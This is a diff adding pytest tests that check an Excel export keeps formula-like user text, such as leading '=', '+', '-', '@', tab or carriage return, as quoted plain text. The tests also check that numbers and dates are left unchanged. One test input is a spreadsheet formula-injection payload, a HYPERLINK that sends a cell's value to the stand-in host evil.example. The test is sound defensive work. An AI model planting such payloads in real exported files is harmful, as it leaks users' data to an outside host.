@@ -87,6 +87,25 @@ def test_excel_sheet_title_is_sanitized():
     assert "/" not in ws.title and ":" not in ws.title and len(ws.title) <= 31
 
 
+@pytest.mark.parametrize("text", ['=HYPERLINK("http://evil.example/?x="&A2,"לחצי")', "+1+1", "-1+1", "@SUM(A1)",
+                                  "\t=1+1", "\r=1+1"])
+def test_excel_text_that_looks_like_formula_stays_text(text):
+    """FIX32 (#284): טקסט של משתמשת לא נשמר כנוסחה פעילה, והערך עצמו לא משתנה."""
+    ws = load_workbook(io.BytesIO(table_xlsx(["שם"], [[text]]))).active
+    # XML שומר CR כ-LF; מה שחשוב הוא שהתו הראשון לא נעלם והתא לא הפך לנוסחה
+    assert ws["A2"].data_type == "s" and ws["A2"].value.replace("\n", "\r") == text
+    assert ws["A2"].quotePrefix is True  # גם עריכה של התא באקסל לא תהפוך אותו לנוסחה
+
+
+def test_excel_numbers_dates_and_plain_text_untouched():
+    from datetime import date
+    ws = load_workbook(io.BytesIO(table_xlsx(["a", "b", "c", "d", "e"], [[-5, 3.5, date(2026, 12, 1), "אסתי", None]]))).active
+    assert [c.value for c in ws[2]][:2] == [-5, 3.5]
+    assert ws["C2"].is_date and ws["C2"].value.date() == date(2026, 12, 1)
+    assert ws["D2"].value == "אסתי" and ws["D2"].quotePrefix is False
+    assert ws["E2"].value is None
+
+
 # ---------------- נקודות קצה והרשאות לכל תפקיד ----------------
 
 @pytest.fixture()
